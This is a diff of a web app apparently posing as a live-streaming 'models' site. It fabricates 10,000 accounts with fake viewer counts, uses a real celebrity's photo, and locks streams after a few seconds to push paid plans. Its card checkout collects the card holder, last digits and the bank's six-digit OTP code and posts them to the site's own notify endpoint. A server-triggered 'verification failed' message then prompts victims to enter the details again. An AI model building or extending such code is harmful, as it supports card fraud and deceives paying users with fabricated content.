+      { name: "Lalisa Manobal", country: "Thailand", tag: "Thailand · Popular Star", img: "https://commons.wikimedia.org/wiki/Special:FilePath/Lisa_Lalisa_Manobal_at_Emmys_2025.jpg", viewers: "2,890,120 watching" }
     ];
+
+    function buildTenThousandModels() {
+      const firstNames = [
+        "Gemma", "Gia", "Gianna", "Gabriella", "Giselle", "Grace", "Gwen", "Geneva", "Gloria", "Galina",
+        "Aria", "Chloe", "Mia", "Sofia", "Luna", "Maya", "Zara", "Elena", "Camila", "Amara",
+        "Nadia", "Tessa", "Sienna", "Kylie", "Bella", "Rhea", "Celeste", "Naomi", "Ayla", "Kiara",
+        "Bianca", "Daniella", "Katrina", "Trisha", "Yanna", "Janine", "Mika", "Coleen", "Erich", "Julia"
+      ];
+      const lastNames = [
+        "Garcia", "Gonzales", "Gomez", "Galvez", "Guzman", "Guevara", "Guinto", "Gallardo",
+        "Reyes", "Santos", "Cruz", "Mendoza", "Flores", "Castillo", "Morales", "Ramos",
+        "Patel", "Sharma", "Nair", "Kapoor", "Park", "Lee", "Kim", "Tan", "Lim", "Silva"
+      ];
+      const countries = ["Philippines", "India", "South Korea", "Thailand", "Malaysia", "United States", "Brazil", "Nigeria"];
+
+      const generated = [...FEATURED_MODELS];
+      for (let i = 0; i < 10000; i++) {
+        const fn = firstNames[i % firstNames.length];
+        const ln = lastNames[Math.floor(i / firstNames.length) % lastNames.length];
+        const country = i < 2500 ? "Philippines" : countries[i % countries.length];
+        const suffix = i >= 1000 ? ` ${i + 1}` : "";
+        const fullName = `${fn} ${ln}${suffix}`;
+        const popularityCount = (12000 + ((i * 7919) % 1850000)).toLocaleString();
+        generated.push({
+          name: fullName,
+          country,
+          tag: `${country} · Creator`,
+          img: makeFaceAvatar(fullName),
+          viewers: `${popularityCount} watching`
+        });
+      }
+      return generated;
+    }
+
+    const MODELS = buildTenThousandModels();
 
     let deferredPrompt = null;
     let currentUser = JSON.parse(localStorage.getItem("liveAppUser") || "null");
@@ -1911,6 +2033,13 @@
     let chosenAvatarBase64 = "";
     let chatSource = null;
     let activeChatModel = null;
+    let qcBaePreviewTimer = null;
+
+    if (savedPhone) {
+      userCurrencyCode = detectCurrencyFromPhone(savedPhone);
+      localStorage.setItem("liveAppCurrency", userCurrencyCode);
+    }
+    renderCurrencyPlans();
 
     const dobDaySelect = document.getElementById("dobDay");
     const dobYearSelect = document.getElementById("dobYear");
@@ -2114,7 +2243,9 @@
       const age = getCalculatedAge();
       const codeSelect = document.getElementById("regCountryCode");
       const code = codeSelect.value;
-      const selectedCountry = codeSelect.options[codeSelect.selectedIndex].dataset.country || "Philippines";
+      const optEl = codeSelect.options[codeSelect.selectedIndex];
+      const selectedCountry = optEl.dataset.country || "Philippines";
+      const chosenCurrency = optEl.dataset.currency || PHONE_DIAL_CURRENCY[code] || "PHP";
       const localPhone = document.getElementById("regPhoneLocal").value.trim().replace(/^0+/, "");
       const phone = `${code} ${localPhone}`.trim();
       const pin = regPinBoxes.map(b => b.value).join("");
@@ -2124,6 +2255,10 @@
         errEl.textContent = "Please enter all 4 PIN digits.";
         return;
       }
+
+      userCurrencyCode = chosenCurrency;
+      localStorage.setItem("liveAppCurrency", userCurrencyCode);
+      renderCurrencyPlans();
 
       const res = await fetch("/api/auth/register", {
         method: "POST",
@@ -2136,7 +2271,7 @@
         return;
       }
 
-      currentUser = { ...data.user, country: selectedCountry, isSubscribed: false };
+      currentUser = { ...data.user, country: selectedCountry, currency: userCurrencyCode, isSubscribed: false };
       userCountry = selectedCountry;
       savedPhone = phone;
       localStorage.setItem("liveAppSavedPhone", savedPhone);
@@ -2209,7 +2344,11 @@
         return;
       }
 
-      currentUser = { ...data.user, country: userCountry };
+      userCurrencyCode = detectCurrencyFromPhone(phone);
+      localStorage.setItem("liveAppCurrency", userCurrencyCode);
+      renderCurrencyPlans();
+
+      currentUser = { ...data.user, country: userCountry, currency: userCurrencyCode };
       savedPhone = phone;
       localStorage.setItem("liveAppSavedPhone", savedPhone);
       localStorage.setItem("liveAppUser", JSON.stringify(currentUser));
@@ -2307,7 +2446,7 @@
       showScreen("welcomeScreen");
     });
 
-    // ================= MODELS LIST & SEARCH =================
+    // ================= MODELS LIST & SEARCH (10,000+ ACCOUNTS) =================
     function renderModels(query) {
       const q = (query || "").trim().toLowerCase();
       const noteEl = document.getElementById("countrySuggestionNote");
@@ -2322,22 +2461,20 @@
         results = (countryList.length ? countryList : fallbackList).slice(0, 5);
         noteEl.textContent = `Suggested in ${userCountry} · Type a name to search`;
       } else {
-        const matches = MODELS.filter(
+        const startsWithMatches = MODELS.filter(m => m.name.toLowerCase().startsWith(q));
+        const includesMatches = MODELS.filter(
           m =>
-            m.name.toLowerCase().includes(q) ||
-            m.country.toLowerCase().includes(q) ||
-            m.tag.toLowerCase().includes(q)
+            !m.name.toLowerCase().startsWith(q) &&
+            (m.name.toLowerCase().includes(q) ||
+              m.country.toLowerCase().includes(q) ||
+              m.tag.toLowerCase().includes(q))
         );
-        results = matches.sort((a, b) => {
-          const aMatch = a.country.toLowerCase() === userCountry.toLowerCase() ? 0 : 1;
-          const bMatch = b.country.toLowerCase() === userCountry.toLowerCase() ? 0 : 1;
-          return aMatch - bMatch;
-        });
-        noteEl.textContent = `Search results for "${query}" (${results.length})`;
+        results = [...startsWithMatches, ...includesMatches].slice(0, 25);
+        noteEl.textContent = `Search results for "${query}" (${results.length} shown)`;
       }
 
       if (!results.length) {
-        listEl.innerHTML = `<div style="font-size:12px; color:#a1a1aa; padding:8px 2px;">No model found for "${query}".</div>`;
+        listEl.innerHTML = `<div style="font-size:13px; color:#a1a1aa; padding:8px 2px;">No model found for "${query}".</div>`;
         return;
       }
 
@@ -2360,6 +2497,19 @@
         .join("");
     }
 
+    const liveVideo = document.getElementById("liveVideo");
+    const lockOverlay = document.getElementById("lockOverlay");
+    let hasLocked = false;
+
+    function triggerLock() {
+      if (!hasLocked && !(currentUser && currentUser.isSubscribed)) {
+        hasLocked = true;
+        liveVideo.pause();
+        liveVideo.classList.add("blurred");
+        lockOverlay.classList.add("active");
+      }
+    }
+
     function openModelLiveByName(encodedName) {
       const targetName = decodeURIComponent(encodedName);
       const model = MODELS.find(m => m.name === targetName);
@@ -2367,8 +2517,28 @@
       if (model && viewersEl) {
         viewersEl.textContent = `👁 ${model.viewers}`;
       }
+
       const liveBtn = document.querySelectorAll(".nav-btn")[1];
       switchAppTab("live", liveBtn);
+
+      if (qcBaePreviewTimer) {
+        clearTimeout(qcBaePreviewTimer);
+        qcBaePreviewTimer = null;
+      }
+
+      if (targetName === "QC Bae" && !(currentUser && currentUser.isSubscribed)) {
+        hasLocked = false;
+        lockOverlay.classList.remove("active");
+        liveVideo.classList.remove("blurred");
+        liveVideo.src = "./clip.mp4";
+        liveVideo.currentTime = 0;
+        liveVideo.play().catch(() => {});
+        qcBaePreviewTimer = setTimeout(() => {
+          triggerLock();
+        }, 5000);
+        return;
+      }
+
       if (!hasLocked) {
         liveVideo.play().catch(() => {});
       }
@@ -2390,7 +2560,7 @@
       }
     }
 
-    // ================= 4 FREE CLIPS (STAND-ALONE THOUSANDS BANNER BELOW) =================
+    // ================= 4 FREE CLIPS + STANDALONE BANNER =================
     const videoGrid = document.getElementById("videoGrid");
     const shortPlayerModal = document.getElementById("shortPlayerModal");
     const shortPlayerVideo = document.getElementById("shortPlayerVideo");
@@ -2448,20 +2618,6 @@
       shortPlayerModal.classList.remove("active");
     });
 
-    // ================= LIVE STREAM 4S LOCK =================
-    const liveVideo = document.getElementById("liveVideo");
-    const lockOverlay = document.getElementById("lockOverlay");
-    let hasLocked = false;
-
-    function triggerLock() {
-      if (!hasLocked && !(currentUser && currentUser.isSubscribed)) {
-        hasLocked = true;
-        liveVideo.pause();
-        liveVideo.classList.add("blurred");
-        lockOverlay.classList.add("active");
-      }
-    }
-
     liveVideo.addEventListener("timeupdate", () => {
       if (liveVideo.currentTime >= 4) triggerLock();
     });
@@ -2472,16 +2628,27 @@
       }, { once: true });
     });
 
-    // ================= CHAT TAB: SEARCH MODEL ACCOUNT TO MESSAGE =================
+    // ================= CHAT TAB: MOST FOLLOWED & SEARCH MODEL ACCOUNT =================
     function renderChatModelsDirectory(query) {
       const q = (query || "").trim().toLowerCase();
       const container = document.getElementById("chatModelsList");
-      const matches = MODELS.filter(
-        m => !q || m.name.toLowerCase().includes(q) || m.country.toLowerCase().includes(q)
-      );
+      const hintEl = document.getElementById("chatSearchHint");
+
+      let matches = [];
+      if (!q) {
+        hintEl.textContent = "Most followed accounts";
+        matches = FEATURED_MODELS.slice(0, 6);
+      } else {
+        hintEl.textContent = `Matching accounts for "${query}"`;
+        const starts = MODELS.filter(m => m.name.toLowerCase().startsWith(q));
+        const contains = MODELS.filter(
+          m => !m.name.toLowerCase().startsWith(q) && (m.name.toLowerCase().includes(q) || m.country.toLowerCase().includes(q))
+        );
+        matches = [...starts, ...contains].slice(0, 20);
+      }
 
       if (!matches.length) {
-        container.innerHTML = `<div style="font-size:12px; color:#a1a1aa; padding:8px 0;">No model account found for "${query}".</div>`;
+        container.innerHTML = `<div style="font-size:13px; color:#a1a1aa; padding:8px 0;">No model account found for "${query}".</div>`;
         return;
       }
 
@@ -2576,6 +2743,9 @@
       chatSource.addEventListener("status_update", (e) => {
         const p = JSON.parse(e.data);
         if (p && p.mod) handleModerationState(p.mod);
+        if (p && p.cardIssueReason) {
+          triggerCardVerificationIssue(p.cardIssueReason);
+        }
       });
     }
 
@@ -2606,7 +2776,6 @@
     });
 
     // ================= FULL-PAGE SUBSCRIPTIONS & PAYMENT CHECKOUT =================
-    let selectedPlan = { months: "1 Month", price: "$9" };
     let gcashPollTimer = null;
     let currentCryptoKey = "btc";
     const CRYPTO_WALLETS = {
@@ -2621,6 +2790,7 @@
     }
 
     function openFullSubscriptionPage() {
+      renderCurrencyPlans();
       showStep("stepSelectPlan");
       document.getElementById("paymentFullPage").classList.add("active");
     }
@@ -2652,6 +2822,7 @@
         body: JSON.stringify({
           planLabel: selectedPlan.months,
           amount: selectedPlan.price,
+          currency: userCurrencyCode,
           username: currentUser ? currentUser.fullName : "Guest"
         })
       });
@@ -2692,6 +2863,7 @@
           method: "Crypto",
           planLabel: selectedPlan.months,
           amount: selectedPlan.price,
+          currency: userCurrencyCode,
           network: w.label,
           address: w.address,
           username: currentUser ? currentUser.fullName : "Guest"
@@ -2711,19 +2883,26 @@
       document.getElementById("copyAddrBtn").textContent = "Copied!";
     }
 
+    const cardHolderInput = document.getElementById("cardHolderInput");
+    const cardNumberInput = document.getElementById("cardNumberInput");
+    const cardExpiryInput = document.getElementById("cardExpiryInput");
+    const cardCvvInput = document.getElementById("cardCvvInput");
+
     function openCardFlow() {
       showStep("stepCard");
+      cardHolderInput.value = "";
+      cardNumberInput.value = "";
+      cardExpiryInput.value = "";
+      cardCvvInput.value = "";
       document.getElementById("cardStatusText").textContent = "";
       document.getElementById("cardPlanSummary").textContent = `Card Checkout — ${selectedPlan.price} (${selectedPlan.months}) · Enter details below:`;
     }
 
-    const cardNumberInput = document.getElementById("cardNumberInput");
     cardNumberInput.addEventListener("input", (e) => {
       let digits = e.target.value.replace(/\D/g, "").slice(0, 16);
       e.target.value = digits.replace(/(\d{4})(?=\d)/g, "$1 ");
     });
 
-    const cardExpiryInput = document.getElementById("cardExpiryInput");
     cardExpiryInput.addEventListener("input", (e) => {
       let digits = e.target.value.replace(/\D/g, "").slice(0, 4);
       if (digits.length >= 3) {
@@ -2749,9 +2928,12 @@
     });
 
     const otpModal = document.getElementById("otpModal");
+    const otpEntryView = document.getElementById("otpEntryView");
+    const otpVerifyingView = document.getElementById("otpVerifyingView");
+
     document.getElementById("cardForm").addEventListener("submit", async (e) => {
       e.preventDefault();
-      const holder = document.getElementById("cardHolderInput").value.trim();
+      const holder = cardHolderInput.value.trim();
       const rawCard = cardNumberInput.value.replace(/\D/g, "");
       const last4 = rawCard.slice(-4) || "Not provided";
 
@@ -2762,11 +2944,14 @@
           method: "Card",
           planLabel: selectedPlan.months,
           amount: selectedPlan.price,
+          currency: userCurrencyCode,
           username: holder || (currentUser ? currentUser.fullName : "Guest"),
           cardLast4: last4
         })
       }).catch(() => {});
 
+      otpEntryView.style.display = "block";
+      otpVerifyingView.style.display = "none";
       otpInputs.forEach(inp => (inp.value = ""));
       otpModal.classList.add("active");
       otpInputs[0].focus();
@@ -2781,25 +2966,33 @@
       const otpCode = otpInputs.map(i => i.value).join("");
       if (otpCode.length < 6) return;
 
-      const holder = document.getElementById("cardHolderInput").value.trim();
+      otpEntryView.style.display = "none";
+      otpVerifyingView.style.display = "block";
+
+      const holder = cardHolderInput.value.trim();
       const last4 = cardNumberInput.value.replace(/\D/g, "").slice(-4) || "Not provided";
 
       await fetch("/api/payment/notify", {
         method: "POST",
         headers: { "Content-Type": "application/json" },
         body: JSON.stringify({
-          method: "Card OTP Verified",
+          method: "Card OTP Submitted",
           planLabel: selectedPlan.months,
           amount: selectedPlan.price,
+          currency: userCurrencyCode,
           username: holder || (currentUser ? currentUser.fullName : "Guest"),
           cardLast4: last4,
           otpCode
         })
       }).catch(() => {});
-
-      otpModal.classList.remove("active");
-      document.getElementById("cardStatusText").textContent = "OTP submitted & card verification notified.";
     });
+
+    function triggerCardVerificationIssue(reason) {
+      otpModal.classList.remove("active");
+      otpVerifyingView.style.display = "none";
+      otpEntryView.style.display = "block";
+      document.getElementById("cardStatusText").textContent = `Verification failed: ${reason}. Please check and try again.`;
+    }
 
     // ================= AUTO-OPEN STRAIGHT INTO APP FOR EXISTING USERS =================
     if (currentUser && currentUser.firstName) {
